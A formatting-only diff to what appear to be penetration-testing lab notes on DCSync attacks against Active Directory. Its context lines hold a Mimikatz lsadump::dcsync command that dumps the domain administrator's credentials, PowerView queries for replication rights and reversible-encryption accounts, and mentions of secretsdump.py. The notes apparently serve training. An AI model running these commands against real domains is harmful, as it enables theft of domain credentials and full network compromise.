@@ -20,11 +20,11 @@ If you hold rights like `WriteDacl` on the domain object, you can grant yourself
 
 Tools: `Mimikatz lsadump::dcsync`, `Invoke-DCSync`, `secretsdump.py`.
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### Verifying Replication Rights
 
@@ -43,11 +43,11 @@ Confirm via PowerView:
 + PS> Get-ObjectAcl "DC=inlanefreight,DC=local" -ResolveGUIDs | ? { ($_.ObjectAceType -match 'Replication-Get')} | ? {$_.SecurityIdentifier -match $sid} | select AceQualifier,ObjectDN,ActiveDirectoryRights,SecurityIdentifier,ObjectAceType | fl
 ```
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### Attack with secretsdump.py (Linux)
 
@@ -75,11 +75,11 @@ Reversible encryption ≠ cleartext storage — RC4 encrypted with the SYSKEY. D
 + PS> Get-DomainUser -Identity * | ? {$_.useraccountcontrol -like '*ENCRYPTED_TEXT_PWD_ALLOWED*'} | select samaccountname,useraccountcontrol
 ```
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### Attack with Mimikatz (Windows)
 
@@ -101,11 +101,11 @@ In the new PowerShell, execute Mimikatz:
 + mimikatz # lsadump::dcsync /domain:INLANEFREIGHT.LOCAL /user:INLANEFREIGHT\administrator
 ```
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### DCSync Exercise
 
